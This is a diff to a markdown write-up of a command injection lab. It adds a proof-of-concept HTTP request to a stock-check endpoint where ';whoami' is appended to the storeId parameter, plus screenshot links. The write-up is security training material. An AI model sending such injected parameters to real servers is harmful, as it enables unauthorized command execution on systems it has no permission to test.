@@ -18,6 +18,20 @@ By injecting shell metacharacters (e.g. | or ;) into the parameters, an attacker
 6. Observe the response containing the username of the account executing the command on the system.
 
 ## <span style="color:#2b6cb0;">Proof of Concept</span>
+![img](images/Lab_03_Command_Injection_Simple/2.png)
+![img](images/Lab_03_Command_Injection_Simple/3.png)
+
+
+```
+POST /product/stock HTTP/2
+...
+
+productId=1&storeId=1;whoami
+```
+
+
+
+![img](images/Lab_03_Command_Injection_Simple/4.png)
 
 
 ## <span style="color:#2b6cb0;">Impact</span>
